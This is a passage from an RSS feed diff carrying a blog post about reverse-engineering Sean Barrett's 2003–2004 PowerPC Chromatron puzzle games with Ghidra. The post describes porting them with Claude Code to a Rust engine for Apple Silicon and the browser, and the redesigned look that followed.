+&lt;li&gt;&lt;strong&gt;Porting&lt;/strong&gt; them to one Rust engine that runs natively on Apple Silicon and,
+as WebAssembly, in any browser.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Redesigning&lt;/strong&gt; the look, with the classic one kept a switch away.&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Claude Code wrote all of the code. I set the direction, made the calls, and
+played every build. By the next evening I was playing all four games, and the
+early levels of the first one came back as pure muscle memory.&lt;/p&gt;
+&lt;figure class=&quot;f-wide site-video&quot;&gt;
+&lt;iframe
+	title=&quot;Chromatron Remake - Classic Laser Puzzles, Now in Your Browser&quot;
+	src=&quot;https://www.youtube-nocookie.com/embed/CMuqV2ZrpB4&quot;
+	allow=&quot;accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share&quot;
+	referrerpolicy=&quot;strict-origin-when-cross-origin&quot; allowfullscreen&gt;
+&lt;/iframe&gt;
+&lt;/figure&gt;
+&lt;script type=&quot;application/ld+json&quot;&gt;
+{
+	&quot;@context&quot;: &quot;https://schema.org&quot;,
+	&quot;@type&quot;: &quot;VideoObject&quot;,
+	&quot;name&quot;: &quot;Chromatron Remake - Classic Laser Puzzles, Now in Your Browser&quot;,
+	&quot;description&quot;: &quot;The Chromatron Remake trailer. Chromatron is a classic laser puzzle series from 2003-2004 by Sean Barrett: place mirrors, filters, prisms and splitters, mix colored light, and light every target. Now playable in the browser and natively on Apple Silicon.&quot;,
+	&quot;thumbnailUrl&quot;: &quot;https://i.ytimg.com/vi/CMuqV2ZrpB4/maxresdefault.jpg&quot;,
+	&quot;uploadDate&quot;: &quot;2026-10-13T23:08:02-07:00&quot;,
+	&quot;duration&quot;: &quot;PT31S&quot;,
+	&quot;embedUrl&quot;: &quot;https://www.youtube.com/embed/CMuqV2ZrpB4&quot;,
+	&quot;url&quot;: &quot;https://www.youtube.com/watch?v=CMuqV2ZrpB4&quot;
+}
+&lt;/script&gt;
+&lt;p class=&quot;f-meta&quot;&gt;The trailer. Its puzzles were made new for the video, not taken from the original levels.&lt;/p&gt;
+&lt;h2 id=&quot;the-game-in-one-picture&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#the-game-in-one-picture&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+The game in one picture&lt;/h2&gt;
+&lt;figure class=&quot;f-figure f-figure--bare&quot;&gt;
+&lt;img src=&quot;concept.svg&quot; alt=&quot;Diagram: a white laser passes a red filter and turns red, a mirror bounces it onto a target, and a green laser hits the same target, which lights up yellow because red and green light add up to yellow.&quot; width=&quot;720&quot; height=&quot;420&quot;&gt;
+&lt;figcaption&gt;Steer colored lasers with mirrors and filters, and mix the light so every target gets exactly its color.&lt;/figcaption&gt;
+&lt;/figure&gt;
+&lt;p&gt;Each level gives you some fixed pieces and a toolbox of movable ones. You drag
+them onto the grid and turn them in 45° steps. Light mixes the way light does, so
+red and green make yellow, and a target only lights up when it gets exactly its
+own color. A level is solved when every target is lit at the same time. Each
+sequel adds stranger pieces: twisters in Chromatron 2, quad-benders in 3, logic
+gates and teleporters in 4.&lt;/p&gt;
+&lt;h2 id=&quot;reverse-engineering&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#reverse-engineering&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Reverse engineering&lt;/h2&gt;
+&lt;p&gt;The Mac versions came out in 2003 and 2004, built for PowerPC. Apple moved to
+Intel in 2006 and kept PowerPC apps running through Rosetta until Mac OS X Lion
+dropped it in 2011. On an Apple Silicon Mac today, they are icons that refuse to
+launch.&lt;/p&gt;
+&lt;p&gt;We set two ground rules. Everything comes from our own reading of the original
+programs, not from anyone else&#39;s port. And no game data goes into the
+repository: the build reads it from the originals, downloaded from Sean&#39;s site
+and pinned by their SHA-256 hashes.&lt;/p&gt;
+&lt;p&gt;What we found inside:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Each game is a single 32-bit, big-endian PowerPC Mach-O executable of 77 to
+94 KB. There are no resource files: the levels, hints, sprites and palette all
+sit in the program&#39;s own data section.&lt;/li&gt;
+&lt;li&gt;Sprites are 24×24 pixels with 8-bit color, packed with PCX-style run-length
+encoding. Every palette value is a multiple of 4, the habit of a 6-bit VGA
+palette.&lt;/li&gt;
+&lt;li&gt;The game draws everything itself into a 640×480 image and hands the whole frame
+to the system on every redraw. It never asks the system for a clock, a timer,
+random numbers or sound, so the original has no animation at all.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;We ran Ghidra headless to decompile the PowerPC code into C. Subagents read the
+output and wrote notes on how each game works, about 6,200 lines in all. Only
+Chromatron 2 was read against the first game; 3 and 4 were read against 2, by
+comparing their code with the addresses masked out, so only real changes showed. The decompiler was not always right. It dropped
+arguments from a system call and turned a byte swap into a meaningless mask, so
+we checked such spots against the raw disassembly in radare2.&lt;/p&gt;
+&lt;p&gt;The best check came from the data itself. Every level stores its movable pieces
+in their solved spots, and the game sweeps them into the toolbox when the level
+opens. So each level is its own test: all of them win from their stored
+placement, except Chromatron 1&#39;s level 16, whose mirror is stored a little off.&lt;/p&gt;
+&lt;p&gt;Along the way we found things I would never have known about otherwise:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;Chromatron 1 has 62 levels inside it, but only 50 are playable. The other 12
+are still there, and they still solve. Chromatron 3&#39;s unused levels have
+placeholder names like &quot;level005&quot;, with hints that just say &quot;foobar&quot; and
+&quot;blah&quot;.&lt;/li&gt;
+&lt;li&gt;Chromatron 3 already has Chromatron 4&#39;s logic gate, starburst and movable
+teleporter fully built in, used only by levels you cannot reach.&lt;/li&gt;
+&lt;li&gt;Each game has a hidden key that wins the level on the spot, and it is a
+different key in each: &lt;code&gt;L&lt;/code&gt;, &lt;code&gt;z&lt;/code&gt;, &lt;code&gt;^&lt;/code&gt; and Ctrl-O.&lt;/li&gt;
+&lt;li&gt;The order of pieces in the toolbox comes from the C library&#39;s &lt;code&gt;qsort&lt;/code&gt;, which
+does not keep ties in order. To match it, the port carries its own copy of
+FreeBSD&#39;s &lt;code&gt;qsort&lt;/code&gt;, the one Mac OS X&#39;s C library was built from.&lt;/li&gt;
+&lt;li&gt;The &quot;silverspaceship.com&quot; at the bottom of the screen is not stored as plain
+text. Each byte is XORed with the one before it, the same way in all four games.&lt;/li&gt;
+&lt;li&gt;If you let go of a piece outside the window, the original could later let you
+drag a wall or a laser. The port cancels the drag instead.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;Lately a project called &lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://github.com/morluto/rea&quot;&gt;REA (Reverse Engineer Anything)&lt;/a&gt;
+has been trending on GitHub. It connects coding agents to Ghidra, IDA Pro and
+Hopper so they can take a program apart and rebuild it. We did not use it;
+Claude Code drove Ghidra from the command line. But it is the same idea: an old
+program you can no longer run does not have to be the end of it.&lt;/p&gt;
+&lt;h2 id=&quot;porting-one-engine-two-platforms&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#porting-one-engine-two-platforms&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Porting: one engine, two platforms&lt;/h2&gt;
+&lt;figure class=&quot;f-figure f-figure--bare&quot;&gt;
+&lt;picture&gt;
+&lt;source media=&quot;(max-width: 600px)&quot; srcset=&quot;how-tall.svg&quot; width=&quot;360&quot; height=&quot;700&quot;&gt;
+&lt;img src=&quot;how-wide.svg&quot; alt=&quot;Diagram drawn as a Chromatron board: white light from the original PowerPC app passes through Ghidra and Claude Code into the Rust engine, a prism that splits it into a red beam lighting the four Mac apps and a blue beam lighting the browser version. A green beam runs from the browser to me and from me back to Claude Code.&quot; width=&quot;760&quot; height=&quot;400&quot;&gt;
+&lt;/picture&gt;
+&lt;figcaption&gt;Drawn as a Chromatron board: the original game is the white light, the Rust engine is the prism, and the green beam is me.&lt;/figcaption&gt;
+&lt;/figure&gt;
+&lt;p&gt;This was never only a port from PowerPC to Apple Silicon. The same Rust engine
+is built twice: as four native apps for Apple Silicon Macs, and as WebAssembly
+for the browser. It is split into layers:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;spectrograph&lt;/code&gt; decodes the original programs. Each app&#39;s build script runs it
+and embeds the game as Rust data, so nothing is parsed at run time.&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;lumen&lt;/code&gt; is the game: the beam tracer, the piece rules, the win check, and the
+save and clipboard formats. It knows nothing about any platform. What differs
+between the four games, from the beam limit to the save file&#39;s bit order, is
+data in one &lt;code&gt;RuleSet&lt;/code&gt;.&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;halation&lt;/code&gt; draws the new look (more on it below).&lt;/li&gt;
+&lt;li&gt;Two thin shells sit on top. On the Mac, it is winit, menus rebuilt from the
+original&#39;s menu file, and Core Text. On the web, it is a canvas, touch controls
+and a little plain JavaScript, with no bundler.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;The browser version is the full game, not a lite edition. The WebAssembly is
+252 KB compressed, and the whole page, all four games included, is under 300 KB.
+Saves and copied solutions keep the original formats, so a solution copied in
+the browser pastes straight into the Mac app. One small catch on the way: Rust&#39;s
+standard clock panics in the browser, so the shells pass the time in instead.&lt;/p&gt;
+&lt;p&gt;We worked the way a careful team would: a design first, then plans split into
+tasks, each built by one Claude subagent and checked by another. The first game
+was playable on my Mac the same night. All four Mac apps shipped the next
+evening, and the browser version the morning after that.&lt;/p&gt;
+&lt;h2 id=&quot;redesign-a-new-look&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#redesign-a-new-look&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Redesign: a new look&lt;/h2&gt;
+&lt;div&gt;
+&lt;div class=&quot;f-segmented&quot; role=&quot;radiogroup&quot; aria-label=&quot;Look&quot; data-f-variants=&quot;look&quot;&gt;
+&lt;label&gt;&lt;input type=&quot;radio&quot; name=&quot;chromatron-look&quot; value=&quot;modern&quot; checked&gt;Dark&lt;/label&gt;
+&lt;label&gt;&lt;input type=&quot;radio&quot; name=&quot;chromatron-look&quot; value=&quot;light&quot;&gt;Light&lt;/label&gt;
+&lt;label&gt;&lt;input type=&quot;radio&quot; name=&quot;chromatron-look&quot; value=&quot;classic&quot;&gt;Classic&lt;/label&gt;
+&lt;/div&gt;
+&lt;ul class=&quot;f-gallery&quot;&gt;
+&lt;li&gt;&lt;img data-f-variant=&quot;look:modern&quot; src=&quot;chromatron1-modern.jpg&quot; alt=&quot;Chromatron, level 46 solved, in the modern look&#39;s dark theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:light&quot; src=&quot;chromatron1-light.jpg&quot; alt=&quot;Chromatron, level 46 solved, in the modern look&#39;s light theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:classic&quot; src=&quot;chromatron1.png&quot; alt=&quot;Chromatron, level 46 solved, in the classic look&quot; width=&quot;640&quot; height=&quot;480&quot;&gt;&lt;span class=&quot;f-gallery__label&quot;&gt;Chromatron&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;&lt;img data-f-variant=&quot;look:modern&quot; src=&quot;chromatron2-modern.jpg&quot; alt=&quot;Chromatron 2, level 22 solved, in the modern look&#39;s dark theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:light&quot; src=&quot;chromatron2-light.jpg&quot; alt=&quot;Chromatron 2, level 22 solved, in the modern look&#39;s light theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:classic&quot; src=&quot;chromatron2.png&quot; alt=&quot;Chromatron 2, level 22 solved, in the classic look&quot; width=&quot;640&quot; height=&quot;480&quot;&gt;&lt;span class=&quot;f-gallery__label&quot;&gt;Chromatron 2&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;&lt;img data-f-variant=&quot;look:modern&quot; src=&quot;chromatron3-modern.jpg&quot; alt=&quot;Chromatron 3, level 41 solved, in the modern look&#39;s dark theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:light&quot; src=&quot;chromatron3-light.jpg&quot; alt=&quot;Chromatron 3, level 41 solved, in the modern look&#39;s light theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:classic&quot; src=&quot;chromatron3.png&quot; alt=&quot;Chromatron 3, level 41 solved, in the classic look&quot; width=&quot;640&quot; height=&quot;480&quot;&gt;&lt;span class=&quot;f-gallery__label&quot;&gt;Chromatron 3&lt;/span&gt;&lt;/li&gt;
+&lt;li&gt;&lt;img data-f-variant=&quot;look:modern&quot; src=&quot;chromatron4-modern.jpg&quot; alt=&quot;Chromatron 4, level 21 solved, in the modern look&#39;s dark theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:light&quot; src=&quot;chromatron4-light.jpg&quot; alt=&quot;Chromatron 4, level 21 solved, in the modern look&#39;s light theme&quot; width=&quot;960&quot; height=&quot;600&quot;&gt;&lt;img data-f-variant=&quot;look:classic&quot; src=&quot;chromatron4.png&quot; alt=&quot;Chromatron 4, level 21 solved, in the classic look&quot; width=&quot;640&quot; height=&quot;480&quot;&gt;&lt;span class=&quot;f-gallery__label&quot;&gt;Chromatron 4&lt;/span&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;/div&gt;
+&lt;p&gt;A few days after the first release, we gave the remake a new look built around
+the light, starting from the style of our trailer. Beams sweep out from their
+lasers, targets flash as they light up, and pieces lift and turn as you move
+them. It runs in the browser and in the Mac apps, with a light theme that follows
+your system.&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;It draws everything itself.&lt;/strong&gt; &lt;code&gt;halation&lt;/code&gt; is a small rasterizer written for
+this game, with no graphics library and no GPU, so the browser and the Mac
+paint the same pixels. Off-the-shelf options were too big for the web or would
+have meant drawing all the art twice.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Light behaves like light.&lt;/strong&gt; In the dark theme, beams add up, with a glow and
+a bloom computed at lower resolution and a soft limit so busy crossings do not
+go flat white. On a light board, added light would vanish, so the light theme
+paints beams over the board and works out the mixed color at every crossing.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Light arrives in order.&lt;/strong&gt; A beam that splits, crosses itself or comes back
+along its own path has to light up the way light would actually travel. Our
+first two attempts got some levels visibly wrong. The third follows the game&#39;s
+own rules, and it is checked against every original level.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Nothing changed by accident.&lt;/strong&gt; The classic pixels stayed byte for byte the
+same through the whole redesign. Every speed-up was checked against about 3,300
+hashes of known-good frames, painting allocates no memory, and an idle game
+uses no CPU.&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;The classic look is still one switch away, the way I remember it: &lt;strong&gt;View ▸
+Classic Look&lt;/strong&gt; on the Mac, &lt;strong&gt;Actions ▸ Classic look&lt;/strong&gt; in the browser.&lt;/p&gt;
+&lt;h2 id=&quot;thank-you-sean&quot;&gt;&lt;a class=&quot;zola-anchor&quot; href=&quot;#thank-you-sean&quot; aria-label=&quot;Link to this section&quot;&gt;#&lt;/a&gt;
+Thank you, Sean&lt;/h2&gt;
+&lt;p&gt;Chromatron is Sean Barrett&#39;s game. The design, the levels, the graphics and the
+text are all his, from Silver Spaceship Software, and you can still get the
+originals from &lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://silverspaceship.com/chromatron/&quot;&gt;silverspaceship.com/chromatron&lt;/a&gt;.
+Thanks also to Hawkpeng79, whose Flash port is how I found the game in the
+first place.&lt;/p&gt;
+&lt;blockquote class=&quot;markdown-alert-note&quot;&gt;
+&lt;p&gt;Chromatron Remake is an unofficial, independent port. It is not affiliated
+with or endorsed by Sean Barrett or Silver Spaceship Software. If he would
+like it taken down, I will take it down.&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;If you played Chromatron back then too,
+&lt;a rel=&quot;noopener external&quot; target=&quot;_blank&quot; href=&quot;https://shengtuo.me/chromatron-remake/&quot;&gt;give it a try&lt;/a&gt;. Your hands might remember
+more than you expect.&lt;/p&gt;
+</description>
+      </item>
+    </channel>
+</rss>
